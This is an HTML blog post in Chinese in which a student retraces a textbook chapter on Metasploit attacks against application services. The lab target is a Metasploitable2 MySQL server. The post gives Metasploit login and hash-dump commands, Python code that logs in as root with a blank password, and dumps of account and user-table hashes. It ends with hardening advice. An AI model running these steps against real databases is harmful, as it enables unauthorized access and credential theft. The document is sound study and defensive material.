@@ -1,0 +1,426 @@
+<!DOCTYPE html>
+<html lang="zh-CN" data-root="../" data-theme="dark" data-theme-mode="auto">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>课本 7.4：用 Metasploit 打应用服务，我在 Metasploitable2 上重走了一遍 | PHANTOM 怪盗日志</title>
+<meta name="description" content="课本第 7 章 7.4 讲的是「使用 Metasploit 对应用程序的攻击」。手头没有 Kali，我就在 Metasploitable2 的 MySQL 上把同一条攻击路径走了一遍：先验空口令，再拖 mysql.user，最后拿到业务库。">
+<meta name="author" content="Phantom">
+<meta name="color-scheme" content="dark light">
+<meta name="theme-color" content="#0B0B0D" media="(prefers-color-scheme: dark)">
+<meta name="theme-color" content="#F1F0EC" media="(prefers-color-scheme: light)">
+<link rel="canonical" href="https://phantom726.github.io/posts/2026-12-01-kali-74-mysql-attack.html">
+
+<meta property="og:type" content="article">
+<meta property="og:site_name" content="PHANTOM 怪盗日志">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:title" content="课本 7.4：用 Metasploit 打应用服务，我在 Metasploitable2 上重走了一遍 | PHANTOM 怪盗日志">
+<meta property="og:description" content="课本第 7 章 7.4 讲的是「使用 Metasploit 对应用程序的攻击」。手头没有 Kali，我就在 Metasploitable2 的 MySQL 上把同一条攻击路径走了一遍：先验空口令，再拖 mysql.user，最后拿到业务库。">
+<meta property="og:url" content="https://phantom726.github.io/posts/2026-12-01-kali-74-mysql-attack.html">
+<meta property="og:image" content="https://phantom726.github.io/assets/img/og.png">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta property="og:image:alt" content="PHANTOM 怪盗日志">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="课本 7.4：用 Metasploit 打应用服务，我在 Metasploitable2 上重走了一遍 | PHANTOM 怪盗日志">
+<meta name="twitter:description" content="课本第 7 章 7.4 讲的是「使用 Metasploit 对应用程序的攻击」。手头没有 Kali，我就在 Metasploitable2 的 MySQL 上把同一条攻击路径走了一遍：先验空口令，再拖 mysql.user，最后拿到业务库。">
+<meta name="twitter:image" content="https://phantom726.github.io/assets/img/og.png">
+<meta property="article:published_time" content="2026-12-01T00:00:00+08:00">
+<meta property="article:modified_time" content="2026-12-01T00:00:00+08:00">
+<meta property="article:section" content="渗透测试">
+<meta property="article:tag" content="Metasploit">
+<meta property="article:tag" content="MySQL">
+<meta property="article:tag" content="弱口令">
+<meta property="article:tag" content="Metasploitable2">
+
+<link rel="icon" href="../favicon.svg" type="image/svg+xml">
+<link rel="apple-touch-icon" href="../assets/img/icon-192.png">
+<link rel="manifest" href="../manifest.webmanifest">
+<link rel="alternate" type="application/rss+xml" title="PHANTOM 怪盗日志" href="../feed.xml">
+<link rel="alternate" type="application/feed+json" title="PHANTOM 怪盗日志" href="../feed.json">
+<link rel="preload" href="../assets/fonts/anton-latin.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../assets/css/p5r.css">
+<script>
+/* 首屏状态：在样式生效前定好主题/字号/动效，避免闪一下。
+   注意：预渲染（Speculation Rules）时 storage 可能不可用，全部包在 try 里。 */
+(function(){var h=document.documentElement;try{
+  if(document.prerendering)h.classList.add('skip-loader');
+  if(sessionStorage.getItem('p5-loaded'))h.classList.add('skip-loader');
+  if(sessionStorage.getItem('p5-wipe')==='out')h.classList.add('wipe-on');
+  var t=localStorage.getItem('p5-theme')||'auto';
+  var light=window.matchMedia('(prefers-color-scheme: light)').matches;
+  h.setAttribute('data-theme', t==='auto' ? (light?'paper':'dark') : t);
+  h.setAttribute('data-theme-mode', t);
+  var fs=localStorage.getItem('p5-fs'); if(fs)h.style.setProperty('--fs-scale', fs);
+  if(localStorage.getItem('p5-motion')==='0')h.setAttribute('data-motion','off');
+}catch(e){}})();
+</script>
+<script type="speculationrules">
+{
+  "prefetch": [
+    {
+      "where": {
+        "and": [
+          { "href_matches": "/*" },
+          { "not": { "href_matches": "/*\\?*" } },
+          { "not": { "selector_matches": "a[target=_blank]" } },
+          { "not": { "selector_matches": "[rel~=nofollow]" } }
+        ]
+      },
+      "eagerness": "moderate"
+    }
+  ]
+}
+</script>
+<script type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@graph": [
+    {
+      "@type": "BlogPosting",
+      "@id": "https://phantom726.github.io/posts/2026-12-01-kali-74-mysql-attack.html#post",
+      "headline": "课本 7.4：用 Metasploit 打应用服务，我在 Metasploitable2 上重走了一遍",
+      "name": "课本 7.4：用 Metasploit 打应用服务，我在 Metasploitable2 上重走了一遍",
+      "description": "课本第 7 章 7.4 讲的是「使用 Metasploit 对应用程序的攻击」。手头没有 Kali，我就在 Metasploitable2 的 MySQL 上把同一条攻击路径走了一遍：先验空口令，再拖 mysql.user，最后拿到业务库。",
+      "inLanguage": "zh-CN",
+      "datePublished": "2026-12-01",
+      "dateModified": "2026-12-01",
+      "url": "https://phantom726.github.io/posts/2026-12-01-kali-74-mysql-attack.html",
+      "mainEntityOfPage": {
+        "@type": "WebPage",
+        "@id": "https://phantom726.github.io/posts/2026-12-01-kali-74-mysql-attack.html"
+      },
+      "author": {
+        "@type": "Person",
+        "name": "Phantom",
+        "url": "https://phantom726.github.io/"
+      },
+      "publisher": {
+        "@type": "Person",
+        "name": "Phantom"
+      },
+      "articleSection": "渗透测试",
+      "keywords": "Metasploit, MySQL, 弱口令, Metasploitable2",
+      "wordCount": 799,
+      "timeRequired": "PT2M",
+      "image": "https://phantom726.github.io/assets/img/og.png"
+    },
+    {
+      "@type": "BreadcrumbList",
+      "itemListElement": [
+        {
+          "@type": "ListItem",
+          "position": 1,
+          "name": "首页",
+          "item": "https://phantom726.github.io/"
+        },
+        {
+          "@type": "ListItem",
+          "position": 2,
+          "name": "学习日志",
+          "item": "https://phantom726.github.io/archive.html"
+        },
+        {
+          "@type": "ListItem",
+          "position": 3,
+          "name": "课本 7.4：用 Metasploit 打应用服务，我在 Metasploitable2 上重走了一遍",
+          "item": "https://phantom726.github.io/posts/2026-12-01-kali-74-mysql-attack.html"
+        }
+      ]
+    }
+  ]
+}
+</script>
+</head>
+<body data-page="post">
+
+<a class="skip" href="#main">跳到正文</a>
+
+<div class="grain" aria-hidden="true"></div>
+<div class="vignette" aria-hidden="true"></div>
+
+<header class="nav" id="nav">
+  <a class="nav__brand" href="../index.html">
+    <span class="nav__mark" aria-hidden="true">P</span>
+    <span class="nav__name">PHANTOM<em>怪盗日志 · TAKE YOUR HEART</em></span>
+  </a>
+  <nav class="nav__menu" id="navMenu" aria-label="主导航">
+    <a href="../index.html">首页<span>HOME</span></a>
+    <a href="../archive.html">学习日志<span>LOGBOOK</span></a>
+    <a href="../tags.html">标签<span>TAGS</span></a>
+    <a href="../about.html">关于<span>ABOUT</span></a>
+  </nav>
+  <div class="nav__side">
+    <button class="icon-btn" id="searchBtn" type="button" aria-label="搜索文章（快捷键 /）" title="搜索　／">
+      <svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" aria-hidden="true"><circle cx="11" cy="11" r="7"/><path d="M20.5 20.5l-4.6-4.6" stroke-linecap="round"/></svg>
+    </button>
+    <button class="icon-btn icon-btn--text" id="settingsBtn" type="button"
+            popovertarget="settings" aria-label="阅读与外观设置" title="阅读与外观">
+      <span aria-hidden="true">Aa</span>
+    </button>
+    <button class="icon-btn nav__burger" id="burger" type="button" aria-label="展开菜单" aria-expanded="false" aria-controls="navMenu">
+      <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" aria-hidden="true"><path d="M3 6h18M3 12h18M3 18h18"/></svg>
+    </button>
+  </div>
+</header>
+
+<main id="main">
+<div class="progress" aria-hidden="true"><div class="progress__bar" id="progressBar"></div></div>
+  <!-- 文章页骨架。外壳（导航 / 页脚 / 面板 / 脚本）在 tools/shell.tpl.html -->
+  <article class="post" data-read="fresh">
+    <header class="post-hero">
+      <div class="wrap post-hero__inner">
+        <nav class="crumb" aria-label="面包屑">
+          <a href="../index.html">首页</a><i>/</i>
+          <a href="../archive.html">学习日志</a><i>/</i>
+          <span>渗透测试</span>
+        </nav>
+        <h1 class="post-title">课本 7.4：用 Metasploit 打应用服务，我在 Metasploitable2 上重走了一遍</h1>
+        <div class="post-meta">
+          <time datetime="2026-12-01">DATE&nbsp;<b>2026-12-01</b></time>
+          
+          <span>799 字 · 约 2 分钟读完</span>
+          <span>FILE&nbsp;<b>2026-12-01-kali-74-mysql-attack.md</b></span>
+        </div>
+      </div>
+    </header>
+
+    <div class="wrap post-body">
+      <div class="prose"><p>课本第 7 章是「渗透攻击」，7.4 那一节的标题是「使用 Metasploit 对应用程序的攻击」——对应的是数据库、Web 这类应用层服务，不是打操作系统。</p>
+<p>我手头没有 Kali，msf 也没装，所以没照着敲 <code>msfconsole</code>。但这一节要讲的东西和工具无关：服务暴露在公网、账号是空的、权限给到了顶。下面用 Metasploitable2 上的 MySQL 把这条路径完整走一遍。</p>
+<h2 id="一先看靶机">一、先看靶机<a class="h-anchor" href="#一先看靶机" aria-label="复制这一节的链接" data-anchor="一先看靶机"></a></h2>
+<p>Metasploitable2，<code>192.168.110.129</code>，MySQL 5.0.51 默认对全网监听 3306，root 账号空口令。这三件事凑在一起，就是课本那节的标准靶子。</p>
+<p>连上去第一件事是读握手包，服务端会主动报版本：</p>
+<div class="code" data-lang="PYTHON" data-lines="4">
+<div class="code__bar"><span class="code__lang">PYTHON</span><span class="code__lines">4 行</span></div>
+<pre><code class="hljs language-python"><span class="hljs-keyword">import</span> socket
+s = socket.socket(); s.settimeout(<span class="hljs-number">4</span>)
+s.connect((<span class="hljs-string">&#x27;192.168.110.129&#x27;</span>, <span class="hljs-number">3306</span>))
+<span class="hljs-built_in">print</span>(s.recv(<span class="hljs-number">64</span>)[<span class="hljs-number">4</span>:<span class="hljs-number">24</span>])</code></pre></div>
+<div class="code" data-lang="CODE" data-lines="1">
+<div class="code__bar"><span class="code__lang">CODE</span><span class="code__lines">1 行</span></div>
+<pre><code class="hljs"><span class="hljs-attribute">b</span>&#x27;<span class="hljs-number">5</span>.<span class="hljs-number">0</span>.<span class="hljs-number">51</span>a-<span class="hljs-number">3</span>ubuntu&#x27;</code></pre></div>
+<p>版本号直接写在握手包里，和 FTP 的 banner 一个道理。</p>
+<h2 id="二课本那条路线">二、课本那条路线<a class="h-anchor" href="#二课本那条路线" aria-label="复制这一节的链接" data-anchor="二课本那条路线"></a></h2>
+<p>书里用的是 Metasploit 的两个模块，一个验账号，一个拖哈希：</p>
+<div class="code" data-lang="BASH" data-lines="12">
+<div class="code__bar"><span class="code__lang">BASH</span><span class="code__lines">12 行</span></div>
+<pre><code class="hljs language-bash">msfconsole
+use auxiliary/scanner/mysql/mysql_login
+<span class="hljs-built_in">set</span> RHOSTS 192.168.110.129
+<span class="hljs-built_in">set</span> USERNAME root
+<span class="hljs-built_in">set</span> BLANK_PASSWORDS <span class="hljs-literal">true</span>
+run
+
+use auxiliary/scanner/mysql/mysql_hashdump
+<span class="hljs-built_in">set</span> RHOSTS 192.168.110.129
+<span class="hljs-built_in">set</span> USERNAME root
+<span class="hljs-built_in">set</span> PASSWORD <span class="hljs-string">&quot;&quot;</span>
+run</code></pre></div>
+<p><code>mysql_login</code> 只做一件事：拿字典一个个试。<code>BLANK_PASSWORDS true</code> 表示先试空口令——很多靶场和真实的老系统都卡在这一步就进去了。<code>mysql_hashdump</code> 拿到权限后读 <code>mysql.user</code>，把口令哈希导出来。</p>
+<h2 id="三没有-msf-时的手工版">三、没有 msf 时的手工版<a class="h-anchor" href="#三没有-msf-时的手工版" aria-label="复制这一节的链接" data-anchor="三没有-msf-时的手工版"></a></h2>
+<p>同一个攻击路径，用 Python 走一遍，反而能看清每一步在做什么：</p>
+<div class="code" data-lang="PYTHON" data-lines="7">
+<div class="code__bar"><span class="code__lang">PYTHON</span><span class="code__lines">7 行</span></div>
+<pre><code class="hljs language-python"><span class="hljs-keyword">import</span> pymysql
+
+conn = pymysql.connect(host=<span class="hljs-string">&#x27;192.168.110.129&#x27;</span>, user=<span class="hljs-string">&#x27;root&#x27;</span>, password=<span class="hljs-string">&#x27;&#x27;</span>,
+                       ssl_disabled=<span class="hljs-literal">True</span>, charset=<span class="hljs-string">&#x27;utf8&#x27;</span>)
+cur = conn.cursor()
+cur.execute(<span class="hljs-string">&#x27;select version(), user(), @@version_compile_os&#x27;</span>)
+<span class="hljs-built_in">print</span>(cur.fetchone())</code></pre></div>
+<p>跑出来：</p>
+<div class="code" data-lang="CODE" data-lines="1">
+<div class="code__bar"><span class="code__lang">CODE</span><span class="code__lines">1 行</span></div>
+<pre><code class="hljs">(<span class="hljs-string">&#x27;5.0.51a-3ubuntu5&#x27;</span>, <span class="hljs-string">&#x27;root@192.168.110.1&#x27;</span>, <span class="hljs-string">&#x27;debian-linux-gnu&#x27;</span>)</code></pre></div>
+<p>第一行就是 <code>root</code>，口令是空的。到这里攻击其实已经结束了——课本那节的「对应用程序的攻击」，门槛往往就这么低。</p>
+<p>接着读账号表：</p>
+<div class="code" data-lang="PYTHON" data-lines="3">
+<div class="code__bar"><span class="code__lang">PYTHON</span><span class="code__lines">3 行</span></div>
+<pre><code class="hljs language-python">cur.execute(<span class="hljs-string">&#x27;select user, host, password from mysql.user&#x27;</span>)
+<span class="hljs-keyword">for</span> row <span class="hljs-keyword">in</span> cur.fetchall():
+    <span class="hljs-built_in">print</span>(row)</code></pre></div>
+<div class="code" data-lang="CODE" data-lines="3">
+<div class="code__bar"><span class="code__lang">CODE</span><span class="code__lines">3 行</span></div>
+<pre><code class="hljs">(<span class="hljs-string">&#x27;debian-sys-maint&#x27;</span>, <span class="hljs-string">&#x27;%&#x27;</span>, <span class="hljs-string">&#x27;&#x27;</span>)
+(<span class="hljs-string">&#x27;root&#x27;</span>, <span class="hljs-string">&#x27;%&#x27;</span>, <span class="hljs-string">&#x27;&#x27;</span>)
+(<span class="hljs-string">&#x27;guest&#x27;</span>, <span class="hljs-string">&#x27;%&#x27;</span>, <span class="hljs-string">&#x27;&#x27;</span>)</code></pre></div>
+<p>三个账号全空口令，<code>host</code> 还是 <code>%</code>，意思是任何地址都能连。<code>guest</code> 这种匿名账号留着，等于给扫描器发邀请函。</p>
+<p>再往下就是正常的拖库：</p>
+<div class="code" data-lang="PYTHON" data-lines="6">
+<div class="code__bar"><span class="code__lang">PYTHON</span><span class="code__lines">6 行</span></div>
+<pre><code class="hljs language-python">cur.execute(<span class="hljs-string">&#x27;show databases&#x27;</span>)
+<span class="hljs-built_in">print</span>([r[<span class="hljs-number">0</span>] <span class="hljs-keyword">for</span> r <span class="hljs-keyword">in</span> cur.fetchall()])
+
+cur.execute(<span class="hljs-string">&#x27;select user, password from dvwa.users&#x27;</span>)
+<span class="hljs-keyword">for</span> row <span class="hljs-keyword">in</span> cur.fetchall():
+    <span class="hljs-built_in">print</span>(row)</code></pre></div>
+<div class="code" data-lang="CODE" data-lines="8">
+<div class="code__bar"><span class="code__lang">CODE</span><span class="code__lines">8 行</span></div>
+<pre><code class="hljs">[<span class="hljs-string">&#x27;information_schema&#x27;</span>, <span class="hljs-string">&#x27;dvwa&#x27;</span>, <span class="hljs-string">&#x27;metasploit&#x27;</span>, <span class="hljs-string">&#x27;mysql&#x27;</span>, <span class="hljs-string">&#x27;owasp10&#x27;</span>,
+ <span class="hljs-string">&#x27;tikiwiki&#x27;</span>, <span class="hljs-string">&#x27;tikiwiki195&#x27;</span>]
+
+(<span class="hljs-string">&#x27;admin&#x27;</span>,   <span class="hljs-string">&#x27;5f4dcc3b5aa765d61d8327deb882cf99&#x27;</span>)
+(<span class="hljs-string">&#x27;gordonb&#x27;</span>, <span class="hljs-string">&#x27;e99a18c428cb38d5f260853678922e03&#x27;</span>)
+(<span class="hljs-string">&#x27;1337&#x27;</span>,    <span class="hljs-string">&#x27;8d3533d75ae2c3966d7e0d4fcc69216b&#x27;</span>)
+(<span class="hljs-string">&#x27;pablo&#x27;</span>,   <span class="hljs-string">&#x27;0d107d09f5bbe40cade3de5c71e9e9b7&#x27;</span>)
+(<span class="hljs-string">&#x27;smithy&#x27;</span>,  <span class="hljs-string">&#x27;5f4dcc3b5aa765d61d8327deb882cf99&#x27;</span>)</code></pre></div>
+<p><code>5f4dcc3b5aa765d61d8327deb882cf99</code> 是 <code>password</code> 的 MD5，<code>e99a18c...</code> 是 <code>abc123</code>。这些哈希是 2008 年的老站遗物，但反查一次就出明文——口令哈希不加盐，等于明文。</p>
+<h2 id="四这一节真正的意思">四、这一节真正的意思<a class="h-anchor" href="#四这一节真正的意思" aria-label="复制这一节的链接" data-anchor="四这一节真正的意思"></a></h2>
+<p>课本把 7.4 单列一节，我觉得落点不在「怎么敲 msf 命令」，而在三件事：</p>
+<ol>
+<li><strong>应用层服务也是入口。</strong> 打操作系统要挑漏洞，打应用服务很多时候只需要一个空口令，成本低一个量级。</li>
+<li><strong>一个账号的口令强度，决定整个库的暴露面。</strong> 拿到 root 之后 <code>mysql.user</code> 就是公开的，接着是业务库，接着是业务数据，一条链下来没有任何门槛。</li>
+<li><strong>metasploit 只是把这三步包成了模块。</strong> <code>mysql_login</code> 等于字典爆破，<code>mysql_hashdump</code> 等于 <code>select</code> 账号表。理解这两件事，没有 msf 也能做。</li>
+</ol>
+<h2 id="五怎么修">五、怎么修<a class="h-anchor" href="#五怎么修" aria-label="复制这一节的链接" data-anchor="五怎么修"></a></h2>
+<div class="table-wrap"><table><thead><tr>
+<th>问题</th>
+<th>改法</th>
+</tr>
+</thead><tbody><tr>
+<td>root 空口令</td>
+<td><code>SET PASSWORD FOR root@localhost = PASSWORD(&#39;强口令&#39;)</code></td>
+</tr>
+<tr>
+<td>账号 host 是 <code>%</code></td>
+<td>只允许业务网段，其余 drop</td>
+</tr>
+<tr>
+<td>匿名 guest 账号</td>
+<td><code>DROP USER &#39;guest&#39;@&#39;%&#39;</code></td>
+</tr>
+<tr>
+<td>3306 对全网监听</td>
+<td><code>bind-address = 127.0.0.1</code>，或者只放行应用服务器</td>
+</tr>
+<tr>
+<td>业务账号权限过大</td>
+<td>只给 <code>SELECT</code> 到具体库的权限，别给 <code>ALL</code></td>
+</tr>
+</tbody></table></div>
+<p>另外，MySQL 的 <code>mysql.user</code> 只要能登录就能读，所以「最小权限」这条不只是防止误操作，也是断掉哈希外泄这条路径。</p>
+<h2 id="六和小结">六、和小结<a class="h-anchor" href="#六和小结" aria-label="复制这一节的链接" data-anchor="六和小结"></a></h2>
+<p>7.4 我原本以为是讲某个高级漏洞利用，看完发现它讲的是常识：服务暴露 + 弱口令 + 权限过大。这三件事在靶场上很容易复现，在真实系统上也一样常见，只是没人愿意承认。</p>
+</div>
+      <aside class="toc" id="toc" aria-label="文章目录"><div class="toc__bar"><span>CONTENTS</span><i id="tocPct">0%</i></div><div class="toc__track"><div class="toc__fill" id="tocFill"></div></div><ul class="toc__list"><li class="lv2"><a href="#一先看靶机" data-t="一先看靶机">一、先看靶机</a></li><li class="lv2"><a href="#二课本那条路线" data-t="二课本那条路线">二、课本那条路线</a></li><li class="lv2"><a href="#三没有-msf-时的手工版" data-t="三没有-msf-时的手工版">三、没有 msf 时的手工版</a></li><li class="lv2"><a href="#四这一节真正的意思" data-t="四这一节真正的意思">四、这一节真正的意思</a></li><li class="lv2"><a href="#五怎么修" data-t="五怎么修">五、怎么修</a></li><li class="lv2"><a href="#六和小结" data-t="六和小结">六、和小结</a></li></ul></aside>
+    </div>
+  </article>
+
+  <div class="wrap">
+    <div class="post-foot">
+      <div class="post-foot__tags"><span class="tag"><span>#Metasploit</span></span><span class="tag"><span>#MySQL</span></span><span class="tag"><span>#弱口令</span></span><span class="tag"><span>#Metasploitable2</span></span></div>
+      <nav class="pager" aria-label="上下篇"><span class="pager__box is-prev is-empty"><span class="pager__dir">← NEWER</span><span class="pager__t">— 没有了 —</span></span><a class="is-next" href="2026-11-29-vsftpd-smiley.html"><span class="pager__dir">OLDER →</span><span class="pager__t">笑脸漏洞：vsftpd 2.3.4 里那个真的后门</span></a></nav>
+    </div>
+  </div>
+
+  <section class="related"><div class="wrap"><h2 class="related__t">RELATED <i>相关阅读</i></h2><div class="related__grid"><a class="related__item" href="2026-11-29-vsftpd-smiley.html"><span class="related__cat">渗透测试</span><span class="related__title">笑脸漏洞：vsftpd 2.3.4 里那个真的后门</span><span class="related__meta">2026.11.29 · 2 min</span></a><a class="related__item" href="2026-11-28-zoomeye-recon.html"><span class="related__cat">渗透测试</span><span class="related__title">ZoomEye 和子域名收集：先有一张资产地图，再谈打哪</span><span class="related__meta">2026.11.28 · 3 min</span></a><a class="related__item" href="2026-11-27-curl-basics.html"><span class="related__cat">渗透测试</span><span class="related__title">curl 常用姿势：我平时真会敲的那几条</span><span class="related__meta">2026.11.27 · 1 min</span></a></div></div></section>
+
+</main>
+
+<footer class="foot">
+  <div class="wrap foot__inner">
+    <div class="foot__big">PHANTOM<br>THIEF LOG</div>
+    <div class="foot__links">
+      <a href="../index.html">首页</a>
+      <a href="../archive.html">学习日志</a>
+      <a href="../tags.html">标签</a>
+      <a href="../about.html">关于</a>
+      <a href="../feed.xml">RSS</a>
+      <a href="https://github.com/phantom726" target="_blank" rel="noopener">GitHub</a>
+    </div>
+    <div class="foot__copy">
+      <span>© 2026 <b>PHANTOM</b> · TAKE YOUR HEART</span>
+      <span><a href="../sitemap.xml">SITEMAP</a> · <a href="../feed.json">JSON FEED</a></span>
+    </div>
+  </div>
+</footer>
+
+<button class="to-top" id="toTop" type="button" aria-label="返回顶部"><span>TOP</span></button>
+
+<!-- ============ 阅读与外观（原生 Popover） ============ -->
+<div class="panel" id="settings" popover>
+  <div class="panel__hd">READING SETUP<em>阅读与外观</em></div>
+
+  <div class="panel__row">
+    <span class="panel__lb">外观</span>
+    <div class="seg" role="group" aria-label="外观模式">
+      <button type="button" data-theme-opt="auto">跟随系统</button>
+      <button type="button" data-theme-opt="dark">深色</button>
+      <button type="button" data-theme-opt="paper">纸白</button>
+    </div>
+  </div>
+
+  <div class="panel__row">
+    <span class="panel__lb">正文字号</span>
+    <div class="seg">
+      <button type="button" data-fs="-1" aria-label="缩小字号">A−</button>
+      <button type="button" data-fs="0" aria-label="恢复默认字号">100%</button>
+      <button type="button" data-fs="1" aria-label="放大字号">A+</button>
+    </div>
+  </div>
+
+  <div class="panel__row">
+    <span class="panel__lb">动效</span>
+    <div class="seg">
+      <button type="button" data-motion-opt="on">全开</button>
+      <button type="button" data-motion-opt="off">减少</button>
+    </div>
+  </div>
+
+  <div class="panel__row">
+    <span class="panel__lb">界面音效</span>
+    <div class="seg">
+      <button type="button" data-sfx-opt="off">关</button>
+      <button type="button" data-sfx-opt="on">开</button>
+    </div>
+  </div>
+
+  <p class="panel__tip">设置存在本机浏览器里，不会上传。按 <kbd>Esc</kbd> 关闭。</p>
+</div>
+
+<!-- ============ 命令面板（原生 dialog，自带焦点管理） ============ -->
+<dialog class="palette" id="palette" aria-label="搜索与快捷命令">
+  <div class="palette__box">
+    <div class="palette__hd">
+      <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.6" aria-hidden="true"><circle cx="11" cy="11" r="7"/><path d="M20.5 20.5l-4.6-4.6" stroke-linecap="round"/></svg>
+      <input id="paletteInput" type="text" placeholder="搜索文章，或输入命令…"
+             autocomplete="off" autocorrect="off" spellcheck="false"
+             role="combobox" aria-expanded="true" aria-controls="paletteList" aria-autocomplete="list">
+      <span class="palette__kbd">ESC</span>
+    </div>
+    <ul class="palette__list" id="paletteList" role="listbox" aria-label="结果"></ul>
+    <div class="palette__ft">
+      <span><kbd>↑</kbd><kbd>↓</kbd> 选择</span>
+      <span><kbd>↵</kbd> 打开</span>
+      <span><kbd>/</kbd> 唤起</span>
+      <span id="paletteCount"></span>
+    </div>
+  </div>
+</dialog>
+<p class="sr-only" id="live" aria-live="polite"></p>
+
+<!-- 转场擦除：仅在不支持原生 View Transitions 的浏览器里启用 -->
+<div class="wipe" id="wipe" aria-hidden="true">
+  <div class="wipe__p"></div><div class="wipe__p"></div><div class="wipe__p"></div><div class="wipe__p"></div><div class="wipe__p"></div>
+  <div class="wipe__stamp"><span>PHANTOM</span></div>
+</div>
+
+<div class="loader" id="loader">
+  <div class="loader__inner">
+    <div class="loader__bar"><div class="loader__fill"></div></div>
+    <div class="loader__t">NOW <i>LOADING</i></div>
+    <div class="loader__s">PHANTOM THIEF LOG</div>
+  </div>
+</div>
+<noscript><style>
+  .loader{display:none!important}
+  .reveal,.pop,.p5-menu__item,.card-hero{opacity:1!important;transform:none!important}
+  .palette,.panel{display:none!important}
+</style></noscript>
+
+<script src="../assets/js/config.js" defer></script>
+<script src="../assets/js/posts-data.js" defer></script>
+<script src="../assets/js/site.js" defer></script>
+</body>
+</html>
